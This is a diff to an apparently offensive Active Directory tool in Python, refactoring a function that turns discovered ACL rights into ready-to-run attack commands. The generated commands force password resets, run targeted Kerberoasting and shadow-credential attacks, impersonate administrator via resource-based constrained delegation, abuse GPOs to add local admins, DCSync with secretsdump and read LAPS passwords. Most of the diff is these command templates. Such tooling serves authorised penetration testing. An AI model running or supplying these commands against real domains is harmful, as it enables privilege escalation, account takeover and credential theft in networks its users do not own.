@@ -144,9 +144,49 @@ def decode_mask(mask):
 
     return rights
 
-def get_exploitation_hint(right, target, obj_type, domain, dc_ip, current_user, current_auth, dc_fqdn, target_fqdn, is_hash=False, gpo_id=None):
+def _shell_quote(value):
+    """Single-quote a value for printed hints (keeps values like HELPDESK01$ intact)."""
+    value = str(value)
+    return "'" + value.replace("'", "'\"'\"'") + "'"
+
+
+def _bloodyad_base(domain, dc_ip, dc_fqdn, current_user, current_auth, is_hash=False, kerberos=False):
+    """Build the common bloodyAD arguments from the active session's auth.
+
+    Kerberos sessions get `-k`; a plaintext password is still passed with `-p`
+    (bloodyAD requests a TGT with it). Hash/ccache-only Kerberos sessions omit
+    `-p` and rely on KRB5CCNAME (the session ccache).
+    """
+    host = dc_fqdn if dc_fqdn else dc_ip
+    parts = ["bloodyAD"]
+    if kerberos:
+        parts.append("-k")
+    parts.extend(["--host", str(host), "-d", str(domain), "-u", _shell_quote(current_user)])
+    if current_auth is not None and str(current_auth) != "" and (not kerberos or not is_hash):
+        auth = f":{current_auth}" if is_hash else current_auth
+        parts.extend(["-p", _shell_quote(auth)])
+    return " ".join(parts)
+
+
+def _impacket_auth(domain, current_user, current_auth, is_hash=False, kerberos=False):
+    """Return (target argument, extra auth flags) for impacket owneredit/dacledit."""
+    if kerberos:
+        return _shell_quote(f"{domain}/{current_user}"), "-k -no-pass"
+    if is_hash:
+        return _shell_quote(f"{domain}/{current_user}"), f"-hashes :{current_auth}"
+    if current_auth is None or str(current_auth) == "":
+        return _shell_quote(f"{domain}/{current_user}"), ""
+    return _shell_quote(f"{domain}/{current_user}:{current_auth}"), ""
+
+
+def get_exploitation_hint(right, target, obj_type, domain, dc_ip, current_user, current_auth, dc_fqdn, target_fqdn, is_hash=False, gpo_id=None, kerberos=False):
     hints = []
     bloody_auth = f":{current_auth}" if is_hash else current_auth
+    bloody_base = _bloodyad_base(domain, dc_ip, dc_fqdn, current_user, current_auth, is_hash, kerberos)
+    qtarget = _shell_quote(target)
+    quser = _shell_quote(current_user)
+    impacket_target, impacket_flags = _impacket_auth(domain, current_user, current_auth, is_hash, kerberos)
+    impacket_auth_suffix = f" {impacket_flags}" if impacket_flags else ""
     if not gpo_id:
         gpo_id = '<GPO-ID>'
     
@@ -154,13 +194,13 @@ def get_exploitation_hint(right, target, obj_type, domain, dc_ip, current_user, 
         #hints.append(("Kerberoasting (WriteSPN)", f"impacket-GetUserSPNs {domain}/{current_user} -request -dc-ip {dc_ip} -target-dn '{target}'"))
         hints.append(("Targeted Kerberoast", f"python3 targetedKerberoast.py -v -d '{domain}' -u '{current_user}' -p '{current_auth}' --dc-host {dc_fqdn if dc_fqdn else dc_ip}"))
     elif right == "User_Force_Change_Password":
-        hints.append(("Force Change Password", f"bloodyAD --host {dc_fqdn if dc_fqdn else dc_ip} -d {domain} -u {current_user} -p {bloody_auth} set password {target} NewPassword123!"))
+        hints.append(("Force Change Password", f"{bloody_base} set password {qtarget} NewPassword123!"))
     elif right == "AddSelf (Self-Membership)" or right == "AddSelf(Self-Membership) - via SELF bit":
         hints.append(("Add Self to Group (impacket)", f"impacket-net group '{target}' {current_user} -add -domain -dc-ip {dc_ip}"))
-        hints.append(("Add Self to Group (bloodyAD)", f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth} add groupMember \"{target}\" {current_user}"))
+        hints.append(("Add Self to Group (bloodyAD)", f"{bloody_base} add groupMember {qtarget} {quser}"))
     elif "Full Control" in right or "Generic All" in right:
         if obj_type == "user":
-            hints.append(("Change Password (GenericAll)", f"bloodyAD --host {dc_ip} -d {domain} -u {current_user} -p {bloody_auth} set password {target} NewPassword123!"))
+            hints.append(("Change Password (GenericAll)", f"{bloody_base} set password {qtarget} NewPassword123!"))
             hints.append(("Targeted Kerberoast", f"python3 targetedKerberoast.py -v -d '{domain}' -u '{current_user}' -p '{current_auth}'"))
             hints.append(("Shadow Credential Attack", f"certipy-ad shadow auto -u {current_user}@{domain} -p {current_auth} -target {target} -dc-ip {dc_ip}"))
         elif obj_type == "computer":
@@ -170,8 +210,8 @@ def get_exploitation_hint(right, target, obj_type, domain, dc_ip, current_user, 
             hints.append(("RBCD Step 3: Get Service Ticket", f"getST.py -spn 'cifs/{target_fqdn}' -impersonate 'administrator' '{domain}/{current_user}:{current_auth}' -dc-ip {dc_ip}"))
             hints.append(("Note", f"If attacking the DC itself, use -spn 'cifs/{dc_fqdn}'"))
         elif obj_type == "group":
-            hints.append(("Give genericall rights on group", f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth} add genericAll {target} {current_user}"))
-            hints.append(("Add group itself", f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth} add groupMember {target} {current_user}"))
+            hints.append(("Give genericall rights on group", f"{bloody_base} add genericAll {qtarget} {quser}"))
+            hints.append(("Add group itself", f"{bloody_base} add groupMember {qtarget} {quser}"))
         elif obj_type == "gpo":
             hints.append(("GPO Abuse - Immediate Scheduled Task", f"python3 pyGPOAbuse.py '{domain}/{current_user}:{bloody_auth}' -gpo-id '{gpo_id}' -f -dc-ip {dc_ip}"))
             hints.append(("GPO Abuse - Add Local Admin", f"python3 pyGPOAbuse.py '{domain}/{current_user}:{bloody_auth}' -gpo-id '{gpo_id}' -localadmin -dc-ip {dc_ip}"))
@@ -203,49 +243,74 @@ def get_exploitation_hint(right, target, obj_type, domain, dc_ip, current_user, 
         hints.append(("DCSync (All Users)", f"secretsdump.py {target_string}{hash_arg} -just-dc"))
     elif "Extended Rights" in right:
         if obj_type == "user":
-            hints.append(("Force Change Password (All Extended Rights)", f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth} set password {target} NewPassword123!"))
+            hints.append(("Force Change Password (All Extended Rights)", f"{bloody_base} set password {qtarget} NewPassword123!"))
         elif obj_type == "computer":
             hints.append(("Read LAPS Password (Option A)", f"nxc smb {target_fqdn if target_fqdn else target} -u {current_user} -p {current_auth} --laps"))
-            hints.append(("Read LAPS Password (Option B)", f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth} get search --filter '(ms-mcs-admpwdexpirationtime=*)' --attr ms-mcs-admpwd,ms-mcs-admpwdexpirationtime"))
+            hints.append(("Read LAPS Password (Option B)", f"{bloody_base} get search --filter '(ms-mcs-admpwdexpirationtime=*)' --attr ms-mcs-admpwd,ms-mcs-admpwdexpirationtime"))
     elif "Write DACL" in right or "WriteDACL" in right:
         if obj_type == "user":
-            bloody_base = f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth}"
-            hints.append(("Grant FullControl (Option A)", f"dacledit.py -action 'write' -rights 'FullControl' -principal '{current_user}' -target '{target}' '{domain}/{current_user}:{current_auth}'"))
-            hints.append(("Grant GenericAll (Option B)", f"{bloody_base} add genericAll {target} {current_user}"))
-            hints.append(("After granting rights", f"python3 targetedKerberoast.py -v -d '{domain}' -u '{current_user}' -p '{current_auth}'\n{bloody_base} set password {target} NewPassword123!\ncertipy-ad shadow auto -u {current_user}@{domain} -p {current_auth} -target {target} -dc-ip {dc_ip}"))
+            hints.append(("Grant FullControl (Option A)", f"dacledit.py -action 'write' -rights 'FullControl' -principal {quser} -target {qtarget} {impacket_target}{impacket_auth_suffix}"))
+            hints.append(("Grant GenericAll (Option B)", f"{bloody_base} add genericAll {qtarget} {quser}"))
+            hints.append(("After granting rights", f"python3 targetedKerberoast.py -v -d '{domain}' -u '{current_user}' -p '{current_auth}'\n{bloody_base} set password {qtarget} NewPassword123!\ncertipy-ad shadow auto -u {current_user}@{domain} -p {current_auth} -target {target} -dc-ip {dc_ip}"))
         elif obj_type == "computer":
-            bloody_base = f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth}"
-            hints.append(("Grant FullControl (Option A)", f"dacledit.py -action 'write' -rights 'FullControl' -principal '{current_user}' -target '{target}' '{domain}/{current_user}:{current_auth}'"))
-            hints.append(("Grant GenericAll (Option B)", f"{bloody_base} add genericAll {target} {current_user}"))
+            hints.append(("Grant FullControl (Option A)", f"dacledit.py -action 'write' -rights 'FullControl' -principal {quser} -target {qtarget} {impacket_target}{impacket_auth_suffix}"))
+            hints.append(("Grant GenericAll (Option B)", f"{bloody_base} add genericAll {qtarget} {quser}"))
             hints.append(("After granting rights", f"certipy-ad shadow auto -u {current_user}@{domain} -p {current_auth} -target {target} -dc-ip {dc_ip}\naddcomputer.py -method LDAPS -computer-name 'ATTACKERSYSTEM5$' -computer-pass 'Summer2019!' -dc-host {dc_fqdn} -domain-netbios {domain} '{domain}/{current_user}:{current_auth}'\nrbcd.py -delegate-from 'ATTACKERSYSTEM5$' -delegate-to '{target}' -action 'write' '{domain}/{current_user}:{current_auth}'\ngetST.py -spn 'cifs/{target_fqdn}' -impersonate 'administrator' '{domain}/ATTACKERSYSTEM5$:Summer2019!'"))
         elif obj_type == "group":
-            bloody_base = f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth}"
-            hints.append(("Grant GenericAll", f"{bloody_base} add genericAll {target} {current_user}"))
-            hints.append(("Add Member to Group", f"{bloody_base} add groupMember {target} {current_user}"))
+            hints.append(("Grant GenericAll", f"{bloody_base} add genericAll {qtarget} {quser}"))
+            hints.append(("Add Member to Group", f"{bloody_base} add groupMember {qtarget} {quser}"))
         elif obj_type == "gpo":
-            hints.append(("WriteDACL on GPO - Grant GenericAll", f"dacledit.py -action 'write' -rights 'FullControl' -principal '{current_user}' -target '{target}' '{domain}/{current_user}:{current_auth}'"))
+            hints.append(("WriteDACL on GPO - Grant GenericAll", f"dacledit.py -action 'write' -rights 'FullControl' -principal {quser} -target {qtarget} {impacket_target}{impacket_auth_suffix}"))
             hints.append(("Then GPO Abuse - Scheduled Task", f"python3 pyGPOAbuse.py '{domain}/{current_user}:{bloody_auth}' -gpo-id '{gpo_id}' -f -dc-ip {dc_ip}"))
             hints.append(("Then GPO Abuse - Add Local Admin", f"python3 pyGPOAbuse.py '{domain}/{current_user}:{bloody_auth}' -gpo-id '{gpo_id}' -localadmin -dc-ip {dc_ip}"))
     elif "Write Owner" in right or "WriteOwner" in right:
+        owneredit = (
+            f"owneredit.py -action write -new-owner {quser} -target {qtarget} "
+            f"{impacket_target}{impacket_auth_suffix}"
+        )
+        dacledit = (
+            f"dacledit.py -action 'write' -rights 'FullControl' -principal {quser} "
+            f"-target {qtarget} {impacket_target}{impacket_auth_suffix}"
+        )
         if obj_type == "user":
-            hints.append(("Take Ownership (Step 1)", f"owneredit.py -action write -new-owner {current_user} -target {target} '{domain}/{current_user}:{current_auth}'"))
-            hints.append(("Grant FullControl (Step 2)", f"dacledit.py -action 'write' -rights 'FullControl' -principal '{current_user}' -target '{target}' '{domain}/{current_user}:{current_auth}'"))
-            hints.append(("Reset Password (Step 3 - Option A)", f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth} set password {target} NewStrongPassword123!"))
+            hints.append(("Take Ownership (Step 1)", owneredit))
+            hints.append(("Grant FullControl (Step 2)", dacledit))
+            hints.append(("Reset Password (Step 3 - Option A)", f"{bloody_base} set password {qtarget} NewStrongPassword123!"))
             hints.append(("Shadow Credentials (Step 3 - Option B)", f"certipy-ad shadow auto -u {current_user}@{domain} -p {current_auth} -target {target} -dc-ip {dc_ip}"))
-            bloody_base = f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth}"
-            hints.append(("bloodyAD-only path", f"{bloody_base} set owner {target} {current_user}\n{bloody_base} add genericAll {target} {current_user}\n{bloody_base} set password {target} NewStrongPassword123!"))
+            hints.append(("bloodyAD-only path", "\n".join([
+                f"{bloody_base} set owner {qtarget} {quser}",
+                f"{bloody_base} add genericAll {qtarget} {quser}",
+                f"{bloody_base} set password {qtarget} NewStrongPassword123!",
+            ])))
         elif obj_type == "computer":
-            hints.append(("Take Ownership (Step 1)", f"owneredit.py -action write -new-owner {current_user} -target {target} '{domain}/{current_user}:{current_auth}'"))
-            hints.append(("Grant FullControl (Step 2)", f"dacledit.py -action 'write' -rights 'FullControl' -principal '{current_user}' -target '{target}' '{domain}/{current_user}:{current_auth}'"))
+            hints.append(("Take Ownership (Step 1)", owneredit))
+            hints.append(("Grant FullControl (Step 2)", dacledit))
             hints.append(("RBCD (Step 3)", f"addcomputer.py -method LDAPS -computer-name 'ATTACKERSYSTEM3$' -computer-pass 'Summer2020!' -dc-host {dc_fqdn} -domain-netbios {domain} '{domain}/{current_user}:{current_auth}'\nrbcd.py -delegate-from 'ATTACKERSYSTEM3$' -delegate-to '{target}' -action 'write' '{domain}/{current_user}:{current_auth}'\ngetST.py -spn 'cifs/{target_fqdn}' -impersonate 'administrator' '{domain}/ATTACKERSYSTEM3$:Summer2020!'"))
-            bloody_base = f"bloodyAD --host {dc_fqdn} -d {domain} -u {current_user} -p {bloody_auth}"
-            hints.append(("bloodyAD path", f"{bloody_base} set owner {target} {current_user}\n{bloody_base} add genericAll {target} {current_user}\n# If successful, proceed with RBCD escalation (Step 3 above)"))
+            hints.append(("bloodyAD path", "\n".join([
+                f"{bloody_base} set owner {qtarget} {quser}",
+                f"{bloody_base} add genericAll {qtarget} {quser}",
+                "# If successful, proceed with RBCD escalation (Step 3 above)",
+            ])))
+        elif obj_type == "group":
+            hints.append(("Take Ownership (Step 1)", owneredit))
+            hints.append(("Grant FullControl (Step 2)", dacledit))
+            hints.append(("Add Member to Group (Step 3)", f"{bloody_base} add groupMember {qtarget} {quser}"))
+            hints.append(("bloodyAD-only path", "\n".join([
+                f"{bloody_base} set owner {qtarget} {quser}",
+                f"{bloody_base} add genericAll {qtarget} {quser}",
+                f"{bloody_base} add groupMember {qtarget} {quser}",
+            ])))
         elif obj_type == "gpo":
-            hints.append(("Take Ownership (Step 1)", f"owneredit.py -action write -new-owner {current_user} -target '{target}' '{domain}/{current_user}:{current_auth}'"))
-            hints.append(("Grant FullControl (Step 2)", f"dacledit.py -action 'write' -rights 'FullControl' -principal '{current_user}' -target '{target}' '{domain}/{current_user}:{current_auth}'"))
+            hints.append(("Take Ownership (Step 1)", owneredit))
+            hints.append(("Grant FullControl (Step 2)", dacledit))
             hints.append(("GPO Abuse (Step 3)", f"python3 pyGPOAbuse.py '{domain}/{current_user}:{bloody_auth}' -gpo-id '{gpo_id}' -f -dc-ip {dc_ip}"))
         else:
-            hints.append(("Take Ownership", f"owneredit.py -action write -new-owner {current_user} -target {target} '{domain}/{current_user}:{current_auth}'"))
+            hints.append(("Take Ownership (Step 1)", owneredit))
+            hints.append(("Grant FullControl (Step 2)", dacledit))
+            hints.append(("bloodyAD-only path", "\n".join([
+                f"{bloody_base} set owner {qtarget} {quser}",
+                f"{bloody_base} add genericAll {qtarget} {quser}",
+            ])))
 
     return hints
 
@@ -454,7 +519,7 @@ def main(args=None):
 
                         auth_val = args.hash if args.hash else args.password
                         is_hash = True if args.hash else False
-                        hints = get_exploitation_hint("ReadGmsaPassword", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id)
+                        hints = get_exploitation_hint("ReadGmsaPassword", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id, kerberos=getattr(args, 'kerberos', False))
                         
                         
                         if hints:
@@ -538,7 +603,7 @@ def main(args=None):
                                 unique_hints = {}
                                 is_hash = True if args.hash else False
                                 for right in rights:
-                                    hints = get_exploitation_hint(right, target_name, obj_type, args.domain, args.dc_ip, args.username, args.hash if args.hash else args.password, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id)
+                                    hints = get_exploitation_hint(right, target_name, obj_type, args.domain, args.dc_ip, args.username, args.hash if args.hash else args.password, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id, kerberos=getattr(args, 'kerberos', False))
                                     if hints:
                                         for name, cmd in hints:
                                             unique_hints[(name, cmd)] = None
@@ -579,7 +644,7 @@ def main(args=None):
                 
                                             auth_val = args.hash if args.hash else args.password
                                             is_hash = True if args.hash else False
-                                            hints = get_exploitation_hint("WriteSPN", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id)
+                                            hints = get_exploitation_hint("WriteSPN", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id, kerberos=getattr(args, 'kerberos', False))
                                             
                                             if hints:
                                                 exploit_panel = Table(box=rich_box.MINIMAL, show_header=False, pad_edge=False)
@@ -616,7 +681,7 @@ def main(args=None):
                 
                                             auth_val = args.hash if args.hash else args.password
                                             is_hash = True if args.hash else False
-                                            hints = get_exploitation_hint("User_Force_Change_Password", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id)
+                                            hints = get_exploitation_hint("User_Force_Change_Password", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id, kerberos=getattr(args, 'kerberos', False))
                                             
                                             if hints:
                                                 exploit_panel = Table(box=rich_box.MINIMAL, show_header=False, pad_edge=False)
@@ -652,7 +717,7 @@ def main(args=None):
                 
                                             auth_val = args.hash if args.hash else args.password
                                             is_hash = True if args.hash else False
-                                            hints = get_exploitation_hint("AddSelf (Self-Membership)", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id)
+                                            hints = get_exploitation_hint("AddSelf (Self-Membership)", target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id, kerberos=getattr(args, 'kerberos', False))
                                             
                                             if hints:
                                                 exploit_panel = Table(box=rich_box.MINIMAL, show_header=False, pad_edge=False)
@@ -704,7 +769,7 @@ def main(args=None):
                                     unique_hints = {}
                                     is_hash = True if args.hash else False
                                     for r in rights:
-                                        hints = get_exploitation_hint(r, target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id)
+                                        hints = get_exploitation_hint(r, target_name, obj_type, args.domain, args.dc_ip, args.username, auth_val, dc_fqdn, target_fqdn, is_hash, gpo_id=gpo_id, kerberos=getattr(args, 'kerberos', False))
                                         if hints:
                                             for name, cmd in hints:
                                                 unique_hints[(name, cmd)] = None
